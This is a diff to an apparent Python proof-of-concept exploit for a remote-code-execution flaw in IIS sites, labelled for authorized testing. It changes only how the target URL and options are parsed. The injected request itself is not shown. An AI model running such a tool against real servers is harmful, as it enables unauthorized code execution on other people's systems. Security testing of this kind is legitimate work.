@@ -379,14 +379,11 @@ def attempt(host, port, tls, request, timeout, insecure, verbose, nonce=None):
     result_storage=_FLOW_RESULT_STORAGE,
     result_serializer="json",
 )
-def main(target_url=None):
+def main(target_url):
     parser = argparse.ArgumentParser(
         description="CVE-2026-142748 (NemesIIS) PoC: one GET request; prints "
                     "NEMESIIS-RCE:<hostname> when the injected VB.NET runs. "
                     "Authorized testing only.")
-    parser.add_argument("--target",
-                        help="base URL of one IIS site, e.g. https://iis.example.com "
-                             "(optional when main() is called with a URL argument)")
     parser.add_argument("--winsxs", action="append",
                         help="WinSxS directory name that holds the page, default.aspx unless --page "
                              "is given; repeatable, replaces the built-in names")
@@ -401,13 +398,13 @@ def main(target_url=None):
     parser.add_argument("--dry-run", action="store_true", help="print the requests instead of sending")
     parser.add_argument("--verbose", action="store_true",
                         help="print response headers and a body preview")
-    # When a URL is passed to main(), ignore sys.argv so other flags cannot
-    # interfere; when it is not, parse the command line as before.
-    args = parser.parse_args([] if target_url else None)
+    # The target URL is a required argument of main(); only the auxiliary
+    # options are read from the command line when the script is run directly.
+    args, _ = parser.parse_known_args()
 
-    target = target_url or args.target
+    target = target_url
     if not target:
-        parser.error("a target URL is required: call main(url) or pass --target")
+        parser.error("a target URL is required as the first argument of main()")
 
     if args.nonce is not None and not re.fullmatch(r"[0-9a-f]{8}", args.nonce):
         parser.error("--nonce must be 8 lowercase hex digits")
@@ -463,4 +460,6 @@ def main(target_url=None):
 
 
 if __name__ == "__main__":
-    main()
+    if len(sys.argv) < 2 or sys.argv[1].startswith("-"):
+        sys.exit("usage: %s <target-url> [options]" % sys.argv[0])
+    main(sys.argv[1])
